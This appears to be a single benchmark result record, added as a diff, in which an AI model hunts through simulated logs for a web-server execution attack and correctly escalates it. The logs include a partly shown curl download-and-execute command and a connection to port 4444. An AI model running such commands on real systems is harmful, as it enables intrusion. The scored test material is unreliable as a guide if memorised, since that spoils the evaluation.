@@ -1,0 +1,178 @@
+{
+  "suite_version": "2026.12.v1",
+  "cache_key": "c8c8c7d7aad9349c",
+  "timestamp_utc": "2026-12-28T12:01:36.853518+00:00",
+  "model_id": "workers-ai/@cf/openai/gpt-oss-20b",
+  "model_slug": "cf-gpt-oss-20b",
+  "model_display_name": "GPT-OSS 20B",
+  "provider": "workers-ai",
+  "track": "autonomous_hunt",
+  "scenario_id": "ta0002_tp_webserver_lotl_script_exec",
+  "tactic_id": "TA0002",
+  "tactic_name": "Execution",
+  "ground_truth_label": "true_positive",
+  "status": "ok",
+  "error": null,
+  "raw_decision": {
+    "verdict": "escalated",
+    "confidence": 0.95,
+    "primary_entity": "app-web-07",
+    "tactic_id": "TA0002",
+    "technique_ids": [
+      "T1059.004",
+      "T1105"
+    ],
+    "cited_evidence_ids": [
+      "ev_ta0002_tp_002",
+      "ev_ta0002_tp_004",
+      "ev_ta0002_tp_005"
+    ],
+    "benign_analysis": "No known deployment or scheduled change on app-web-07; the observed shell and external download violate the production policy and are not accounted for by legitimate tooling.",
+    "rationale": "Process tree shows java spawning sh, which executed curl to download a binary from 198.51.100.120 and launched it as www-data. An outbound TCP connection to that IP is also logged. These events directly support the hypothesis of unauthorized remote command execution."
+  },
+  "scores": {
+    "overall": 0.9999,
+    "decision_correct": true,
+    "decision_score": 1.0,
+    "false_positive": false,
+    "false_negative": false,
+    "evidence_grounding": 1.0,
+    "hallucinated_citations": 0,
+    "cited_valid_ids": [
+      "ev_ta0002_tp_002",
+      "ev_ta0002_tp_004",
+      "ev_ta0002_tp_005"
+    ],
+    "cited_invalid_ids": [],
+    "mitre_accuracy": 1.0,
+    "query_validity": 1.0,
+    "brier_score": 0.0025,
+    "soar_safety": null,
+    "soar_violation": false,
+    "tool_calls_total": 9,
+    "notes": []
+  },
+  "usage": {
+    "prompt_tokens": 37422,
+    "completion_tokens": 1297,
+    "cached_tokens": 0,
+    "neurons": 715.7720260620117,
+    "cost_usd": 0.0078735,
+    "api_calls": 9,
+    "latency_ms": 11237.6
+  },
+  "trace": [
+    {
+      "turn": 1,
+      "tool_name": "search_events",
+      "arguments": {
+        "query": "device.hostname=\"app-web-07\" AND timestamp >= \"2026-12-27T14:00:00Z\" AND timestamp <= \"2026-12-27T14:30:00Z\" AND class_uid=1007 | table timestamp, id, class_uid, actor.user.name, process.parent_process.name, process.name, process.cmd_line",
+        "limit": 50
+      },
+      "ok": true,
+      "row_count": 5,
+      "output_preview": "{\"ok\": true, \"rows\": [{\"timestamp\": \"2026-12-27T14:04:12Z\", \"id\": \"ev_ta0002_tp_002\", \"class_uid\": 1007, \"actor.user.name\": \"www-data\", \"process.parent_process.name\": \"java\", \"process.name\": \"sh\", \"process.cmd_line\": \"/bin/sh -c curl -sS ht"
+    },
+    {
+      "turn": 2,
+      "tool_name": "search_events",
+      "arguments": {
+        "query": "dst_endpoint.ip=\"198.51.100.120\" AND timestamp >= \"2026-12-27T14:00:00Z\" AND timestamp <= \"2026-12-27T14:30:00Z\" | table timestamp, id, class_uid, src_endpoint.ip, dst_endpoint.ip, dst_endpoint.port, process.name, actor.user.name",
+        "limit": 20
+      },
+      "ok": true,
+      "row_count": 1,
+      "output_preview": "{\"ok\": true, \"rows\": [{\"timestamp\": \"2026-12-27T14:04:18Z\", \"id\": \"ev_ta0002_tp_005\", \"class_uid\": 4001, \"src_endpoint.ip\": \"10.10.3.7\", \"dst_endpoint.ip\": \"198.51.100.120\", \"dst_endpoint.port\": 4444, \"process.name\": null, \"actor.user.name\""
+    },
+    {
+      "turn": 3,
+      "tool_name": "search_events",
+      "arguments": {
+        "query": "device.hostname=\"app-web-07\" AND class_uid=4001 AND dst_endpoint.ip=\"198.51.100.120\"",
+        "limit": 10
+      },
+      "ok": true,
+      "row_count": 1,
+      "output_preview": "{\"ok\": true, \"rows\": [{\"id\": \"ev_ta0002_tp_005\", \"time\": \"2026-12-27T14:04:18Z\", \"timestamp\": \"2026-12-27T14:04:18Z\", \"class_uid\": 4001, \"category_uid\": 4, \"activity_id\": 1, \"status_id\": 1, \"severity_id\": 4, \"metadata_log_source\": \"crowdstr"
+    },
+    {
+      "turn": 4,
+      "tool_name": "search_events",
+      "arguments": {
+        "query": "device.hostname=\"app-web-07\" AND class_uid=1007 AND process.name=\"cron\" | table timestamp, id, actor.user.name, process.cmd_line",
+        "limit": 10
+      },
+      "ok": true,
+      "row_count": 0,
+      "output_preview": "{\"ok\": true, \"rows\": [], \"total_matched\": 0, \"error\": null, \"executed_sql\": \"SELECT * FROM (SELECT \\\"timestamp\\\" AS \\\"timestamp\\\", \\\"id\\\" AS \\\"id\\\", \\\"actor_user_name\\\" AS \\\"actor.user.name\\\", \\\"process_cmd_line\\\" AS \\\"process.cmd_line\\\" FR"
+    },
+    {
+      "turn": 5,
+      "tool_name": "search_events",
+      "arguments": {
+        "query": "device.hostname=\"app-web-07\" AND process.name=\"svc-deploy\" | table timestamp, id, actor.user.name, process.cmd_line",
+        "limit": 10
+      },
+      "ok": true,
+      "row_count": 0,
+      "output_preview": "{\"ok\": true, \"rows\": [], \"total_matched\": 0, \"error\": null, \"executed_sql\": \"SELECT * FROM (SELECT \\\"timestamp\\\" AS \\\"timestamp\\\", \\\"id\\\" AS \\\"id\\\", \\\"actor_user_name\\\" AS \\\"actor.user.name\\\", \\\"process_cmd_line\\\" AS \\\"process.cmd_line\\\" FR"
+    },
+    {
+      "turn": 6,
+      "tool_name": "search_events",
+      "arguments": {
+        "query": "device.hostname=\"app-web-07\" AND file.path LIKE \"%/.cache_upd%\" | table timestamp, id, file.path, file.hashes.sha256",
+        "limit": 10
+      },
+      "ok": true,
+      "row_count": 0,
+      "output_preview": "{\"ok\": true, \"rows\": [], \"total_matched\": 0, \"error\": null, \"executed_sql\": \"SELECT * FROM (SELECT \\\"timestamp\\\" AS \\\"timestamp\\\", \\\"id\\\" AS \\\"id\\\", \\\"file_path\\\" AS \\\"file.path\\\", \\\"file_sha256\\\" AS \\\"file.hashes.sha256\\\" FROM (SELECT * FR"
+    },
+    {
+      "turn": 7,
+      "tool_name": "search_events",
+      "arguments": {
+        "query": "actor.user.name=\"www-data\" AND process.cmd_line LIKE \"%curl%\" AND timestamp >= \"2026-12-27T14:00:00Z\" AND timestamp <= \"2026-12-27T14:30:00Z\" | table timestamp, id, process.name, process.cmd_line",
+        "limit": 10
+      },
+      "ok": true,
+      "row_count": 0,
+      "output_preview": "{\"ok\": true, \"rows\": [], \"total_matched\": 0, \"error\": null, \"executed_sql\": \"SELECT * FROM (SELECT \\\"timestamp\\\" AS \\\"timestamp\\\", \\\"id\\\" AS \\\"id\\\", \\\"process_name\\\" AS \\\"process.name\\\", \\\"process_cmd_line\\\" AS \\\"process.cmd_line\\\" FROM (SE"
+    },
+    {
+      "turn": 8,
+      "tool_name": "get_prevalence",
+      "arguments": {
+        "field": "process.name",
+        "value": "sh"
+      },
+      "ok": true,
+      "row_count": null,
+      "output_preview": "{\"field\": \"process.name\", \"value\": \"sh\", \"count\": 1, \"total_events\": 11, \"percentage\": 9.09, \"prevalence_pct\": 9.09, \"distinct_values\": 6, \"sample_event_ids\": [\"ev_ta0002_tp_002\"]}"
+    },
+    {
+      "turn": 9,
+      "tool_name": "submit_hunt_verdict",
+      "arguments": {
+        "verdict": "escalated",
+        "confidence": 0.95,
+        "primary_entity": "app-web-07",
+        "tactic_id": "TA0002",
+        "technique_ids": [
+          "T1059.004",
+          "T1105"
+        ],
+        "cited_evidence_ids": [
+          "ev_ta0002_tp_002",
+          "ev_ta0002_tp_004",
+          "ev_ta0002_tp_005"
+        ],
+        "benign_analysis": "No known deployment or scheduled change on app-web-07; the observed shell and external download violate the production policy and are not accounted for by legitimate tooling.",
+        "rationale": "Process tree shows java spawning sh, which executed curl to download a binary from 198.51.100.120 and launched it as www-data. An outbound TCP connection to that IP is also logged. These events directly support the hypothesis of unauthorized remote command execution."
+      },
+      "ok": true,
+      "row_count": null,
+      "output_preview": "Terminal verdict submitted."
+    }
+  ]
+}
